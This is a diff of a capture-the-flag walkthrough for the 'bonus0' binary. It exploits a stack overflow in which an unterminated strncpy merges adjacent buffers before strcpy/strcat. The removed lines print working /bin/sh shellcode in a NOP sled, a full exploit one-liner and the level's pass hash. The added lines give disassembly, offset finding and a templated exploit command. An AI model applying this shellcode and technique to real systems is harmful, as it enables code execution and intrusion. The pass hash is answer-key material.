@@ -1,251 +1,233 @@
 # Intro
 
-This guide describes the process used to exploit a legacy stack-based buffer overflow in the `bonus0` executable. The vulnerability comes from unsafe string handling that allows input to overflow a fixed-size stack buffer and eventually overwrite control data such as the saved frame pointer and return address.
+This guide describes the process used to exploit a stack-based buffer overflow in the bonus0 executable. The vulnerability is caused by a dangerous combination of fixed-size stack allocations, an unterminated0 `strncpy`, and a subsequent `strcat`.
 
-The objective is to redirect execution into shellcode placed in the process environment, which ultimately triggers `system("/bin/sh")` or an equivalent `execve("/bin/sh")` payload.
-
-# Exploit
-
-The `bonus0` binary contains a stack overflow caused by concatenating user-controlled strings into a fixed-size local buffer using legacy C string functions.
-
-Because the program does not properly terminate or bound-check the buffer, it becomes possible to:
-
-- fill the destination buffer exactly
-- leave it unterminated
-- force `strcat()` to scan past the intended boundary
-- overwrite saved stack data
-- redirect execution flow to attacker-controlled memory
+The objective is to manipulate input sizes so the program fails to null-terminate a string, causing a concatenation function to write out-of-bounds, overwrite the saved return address `(EIP), and trigger execution of a shellcode payload stored in the environment.
 
 ---
 
-# Type of Exploit
+# Exploit
 
-## Stack-Based Buffer Overflow
+The bonus0 binary contains a stack overflow logic flaw involving data passed between three functions: <main>, <pp>, and <p>. 
 
-The vulnerability is caused by unsafe string operations on a fixed-size stack buffer.
+The exploit abuses how `strncpy` behaves when a source string is exactly the length of the destination buffer. Because the program does not manually terminate the string before calling `strcpy` and `strcat`, it becomes possible to:
+* perfectly align two adjacent stack buffers
+* eliminate the null terminator separating them
+* force `strcpy` and `strcat` to read past intended bounds
+* overwrite the saved return address in main
+* redirect execution to spawn a shell
 
-A typical pattern is:
 
-```c
-strncpy(buffer, input, 20);
-strcat(buffer, second_input);
-```
+# Type of exploit
 
-If the first copy fills the buffer completely, no null terminator is guaranteed. When `strcat()` runs, it keeps scanning memory until it finds a `\0`, even if that means reading beyond the local stack buffer.
+Stack-Based Buffer Overflow via Unterminated Strings
+The vulnerability is caused by improper string termination assumptions before concatenation.
 
-This allows the attacker to overwrite:
+When `strncpy` copies exactly n bytes into a buffer of size n, it does not append a null byte (\0). If a later function like `strcat` operates on that buffer, it reads sequentially through memory until it accidentally encounters a \0, treating adjacent memory as part of the string.
 
-- saved frame pointer
-- saved return address
-- nearby stack metadata
+This allows the attacker to merge adjacent buffers and overflow the target destination string, overwriting stack control data.
 
 ---
 
 # Step by step
 
-## Step 0 – Place Shellcode in the Environment
-
-The payload is first stored in an environment variable so it lives in process memory.
-
-Example:
+## Step 0 - Execute the Binary
+Start the binary normally to observe its behavior:
 
 ```bash
-export PAYLOAD=$(python -c 'print "\x90"*50000 + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80"')
+./bonus0
 ```
 
-### Why this works
+Initial output:
+```bash
+ - 
+```
 
-Environment variables are mapped into the process stack area when the program starts. A large NOP sled makes the shellcode easier to reach because the return address only needs to land somewhere inside the sled.
+The program prompts for input twice, formats the two strings together, prints the result, and exits.
 
 ---
 
-## Step 1 – Fill the First Buffer Exactly
+## Step 1 - Identify the Vulnerability
 
-The first input is crafted to fully occupy the local buffer.
+Before exploiting, we need to understand how the program reads our input.
 
-Example:
+```bash
+objdump -d bonus0
+```
 
+We analyze the `<p>` function, which handles reading the user input.
+
+```bash
+80484e1:    e8 9a fe ff ff             call   8048380 <read@plt>
+...
+80484f7:    e8 d4 fe ff ff             call   80483d0 <strchr@plt>
+80484fc:    c6 00 00                   movb   $0x0,(%eax)
+...
+8048505:    c7 44 24 08 14 00 00 00    movl   $0x14,0x8(%esp)     ; Size: 20 bytes
+...
+8048517:    e8 d4 fe ff ff             call   80483f0 <strncpy@plt>
+```
+
+```C
+void p(char *dest, char *prompt) {
+    char local_buf[4096];
+    puts(prompt);
+    read(0, local_buf, 4096);
+    
+    char *newline = strchr(local_buf, '\n');
+    *newline = '\0'; // Strips the newline
+    
+    strncpy(dest, local_buf, 20); // Copies EXACTLY 20 bytes
+}
+```
+
+### Result:
+The vulnerability is exposed: `strncpy` copies up to 20 bytes (0x14). If we provide exactly 20 characters, the destination buffer will be completely full, and `strncpy` will not write a null-terminator.
+
+---
+
+## Step 2 - Stack analysis
+
+Next, we look at the `<pp>` function, which calls `<p>` twice to fill two local buffers.
+
+We analyze the stack frame of `<pp>` to see where these buffers live in memory relative to each other.
+
+```bash
+804852e:    8d 45 d0                   lea    -0x30(%ebp),%eax    ; Buffer 1
+8048534:    e8 7b ff ff ff             call   80484b4 <p>
+...
+8048541:    8d 45 e4                   lea    -0x1c(%ebp),%eax    ; Buffer 2
+8048547:    e8 68 ff ff ff             call   80484b4 <p>
+```
+
+```C
+void pp(char *final_dest) {
+    char buf1[20]; // Located at ebp-0x30
+    char buf2[20]; // Located at ebp-0x1c
+    
+    p(buf1, " - ");
+    p(buf2, " - ");
+    
+    strcpy(final_dest, buf1);
+    strcat(final_dest, buf2); // Concatenates them into main's buffer
+}
+```
+
+### Result:
+By doing the math on the stack addresses, we find something critical:
+* 0x1c (28) minus -0x30 (48) equals exactly 20 bytes.
+The two buffers are perfectly adjacent in memory. There is no padding between them.
+
+---
+
+## Step 3 - Discover Buffer Collision
+
+We now know:
+1. buf1 and buf2 are touching in memory.
+2. strncpy leaves buf1 unterminated if we feed it 20 bytes.
+
+If we send exactly 20 'A's for the first input, and 20 'B's for the second input, the memory layout looks like this:
+
+```bash
+[ buf1 (20 bytes) ][ buf2 (20 bytes) ]\0
+AAAAAAAAAAAAAAAAAAAABBBBBBBBBBBBBBBBBBBB\0
+```
+
+Because buf1 lacks a `\0`, when the program calls `strcpy(final_dest, buf1)`, it doesn't just copy the 20 'A's. It keeps reading right into buf2, copying 40 bytes into final_dest.
+When `strcat(final_dest, buf2)` is called immediately after, it appends the 20 'B's again at the end of the 40 bytes, massively overflowing the final_dest buffer.
+
+---
+
+## Step 4 - Identify the Goal and Execution Path
+
+We look at `<main> to see where final_dest actually lives.
+
+```bash
+80485a4:    push   %ebp
+...
+80485aa:    sub    $0x40,%esp                ; Allocate 64 bytes on stack
+80485ad:    lea    0x16(%esp),%eax
+80485b1:    mov    %eax,(%esp)
+80485b4:    call   804851e <pp>              ; Pass pointer to main's stack
+```
+
+The target destination buffer lives on `<main>'s` stack frame. By overflowing this buffer using the `strcpy/strcat` chain in `<pp>`, we can overwrite the saved Return Address `(EIP)` of `<main>`, taking control of the instruction pointer when main exits.
+
+To execute a shell, we must carefully measure how many bytes it takes to reach main's `EIP`, and redirect it to a payload.
+
+---
+
+## Step 5 - Getting the offset
+
+Before writing an exploit, we must find the exact distance to the `EIP`.
+
+```bash
+gdb ./bonus0
+(gdb) run
+```
+
+Input a cyclic pattern or a measured string:
 ```text
 AAAAAAAAAAAAAAAAAAAA
+BBBBBBBBBBBBBBBBBBBB
 ```
 
-This is 20 bytes of filler.
+After the program crashes, we inspect the registers to see where `EIP` was overwritten.
 
-### Why this matters
-
-If the buffer is filled exactly, `strncpy()` may not append a null terminator. That leaves the destination string unterminated, which is exactly what makes `strcat()` dangerous.
-
----
-
-## Step 2 – Build the Second Input
-
-The second input contains padding followed by a return address that points into the environment block.
-
-Example layout:
-
-```text
-BBBBBBBBB + <return address>
-```
-
-### Why this works
-
-The padding shifts the overwrite so the final 4-byte address lands on the saved return address.
-
-That return address is chosen to point into:
-
-```text
-PAYLOAD
-```
-
-where the NOP sled and shellcode were stored.
-
----
-
-## Step 3 – Understand the `strcat()` Effect
-
-When the binary performs concatenation, it must first find the end of the first string.
-
-If the first buffer has no `\0`, `strcat()` keeps reading memory beyond the local array until it finds one.
-
-That behavior causes the stack layout to collapse into attacker-controlled data, eventually overwriting control-flow data such as the return address.
-
----
-
-## Step 4 – Maintain Input Timing
-
-The exploit uses two separate inputs, so timing matters.
-
-A common approach is to feed the first string, pause briefly, then feed the second string.
-
-Example:
-
-```python
-sys.stdout.write(input1 + "\n")
-sys.stdout.flush()
-time.sleep(0.5)
-sys.stdout.write(input2 + "\n")
-sys.stdout.flush()
-```
-
-### Why this works
-
-The target program reads input in stages. If both values arrive too early, the program may consume them incorrectly or fail to reach the intended vulnerable path in the right order.
-
----
-
-## Step 5 – Keep Standard Input Open
-
-When the payload spawns a shell, the shell needs an open stdin stream.
-
-Example:
 
 ```bash
-(python -c '...'; cat) | ./target_binary
+(gdb) info registers
+(gdb) x/32wx $esp
 ```
 
-### Why this works
-
-`cat` keeps the pipe open, so the spawned shell stays interactive instead of immediately exiting on EOF.
-
----
-
-# Memory Flow
-
-## Environment Stage
-
-The shellcode is loaded into the environment as a large NOP sled followed by shellcode.
-
-## Stack Stage
-
-The first user input fills the vulnerable local buffer.
-
-## Overflow Stage
-
-The second input extends into saved stack data and overwrites the return address.
-
-## Execution Stage
-
-When the function returns, execution jumps into the NOP sled and slides into the shellcode.
+### Result:
+By examining the crash state, we determine exactly how many padding bytes are required in the second input to align our target memory address directly over the saved `EIP`.
 
 ---
 
-# Payload Breakdown
-
-| Component | Purpose |
-|---|---|
-| `\x90 * 50000` | Large NOP sled |
-| shellcode bytes | Spawns `/bin/sh` |
-| `20 bytes filler` | Fills the local buffer |
-| `9 bytes padding` | Reaches the return address |
-| `4-byte target address` | Redirects execution into the environment |
-
----
-
-# How the Values Are Found
-
-## Buffer Size
-
-The local buffer size is found by inspecting the binary in GDB or by reading the disassembly.
-
-Useful commands:
-
-```gdb
-disassemble main
-disassemble vuln_function
-```
-
-Look for stack allocations and calls to `strncpy()` / `strcat()`.
-
----
-
-## Return Address Offset
-
-The overwrite offset is found by testing with repeated patterns and checking where the saved return address gets corrupted.
-
-Useful commands:
-
-```gdb
-run
-info registers
-x/32wx $esp
-bt
-```
-
-If EIP changes to something like `0x41414141`, the offset is confirmed.
-
----
-
-## Environment Address
-
-The shellcode address is found by examining the process environment and stack mapping.
-
-Useful commands:
-
-```gdb
-info proc mappings
-x/200x $esp
-```
-
-You can also print the environment from the shell before launching the binary:
+## Step 6 - Place Shellcode in the Environment variables
+Because we don't have enough clean space to execute shellcode directly inside the heavily manipulated string buffers, we store the payload in an environment variable.
 
 ```bash
-env | grep PAYLOAD
+export PAYLOAD=$(python -c 'print "\x90"*100000 + "<SHELLCODE_STRING>"')
 ```
+
+We write a small C program or use GDB to find the memory address of the PAYLOAD environment variable.
+
+### Result:
+We obtain a memory address pointing directly into our massive `NOP` sled (e.g., <ENV_PAYLOAD_ADDRESS>). Because the `NOP` sled is huge, the exact address doesn't need to be perfectly precise, just close enough to land inside the sled.
 
 ---
 
-# Final Exploit Structure
+## Step 7 - Trigger the Exploit
 
-A typical execution flow looks like this:
+We construct the final payload using our offset and our environment address.
 
 ```bash
-export PAYLOAD=$(python -c 'print "\x90"*50000 + shellcode')
-(python -c 'print "A"*20; print "B"*9 + target_address'; cat) | ./bonus0
+(python -c 'print "A"*20; print "B"*<EIP_OFFSET> + "<ENV_PAYLOAD_ADDRESS>"'; cat) | ./bonus0
 ```
 
-The exact target address is chosen so the overwritten return address points into the environment buffer containing the NOP sled.
+### Action:
+1. The first 20 'A's fill buf1 perfectly, removing the null terminator.
+2. The second input provides padding and the target memory address.
+3. The program concatenates them, overflows main's buffer, and replaces the saved `EIP`.
+4. The cat command keeps stdin open.
 
-# Pass
-```text
-cd1f77a585965341c37a1774a1d1686326e1fc53aaa5459c840409d4d06523c9
-```
+### Result:
+When main returns, execution jumps to <ENV_PAYLOAD_ADDRESS>, slides down the `NOP` sled, executes the shellcode, and spawns an interactive `/bin/sh` shell.
+
+
+SUMMARY CHEAT SHEET
+
+|Command / Component     | Action          | Purpose |
+|---|---|---|
+|export PAYLOAD=...      | Stores payload  | Provides a safe, large execution space|
+|print "A"*20            | Fills buf1      | Eliminates null terminator, bridging buffers|
+|<EIP_OFFSET> bytes      | Fills stack     | Bridges the gap between buffer and saved `EIP`|
+|<ENV_PAYLOAD_ADDRESS>   | Overwrites `EIP  | Redirects execution flow to the shellcode|
+|cat                     | Keeps open      | Prevents spawned shell from immediately closing|
+
+
+WHY THIS WORKS
+
+The exploit works because of a cascading failure in string handling. The programmer allocated exactly 20 bytes for buf1 and used `strncpy(buf1, input, 20)`. They assumed it would act like a standard C string. Because the compiler placed buf1 and buf2 adjacent to each other on the stack without padding, filling buf1 seamlessly merged it with buf2. When `strcpy` was later called, it copied both buffers as if they were one massive string, causing a catastrophic buffer overflow in main's stack frame and giving the attacker total control over the return address.
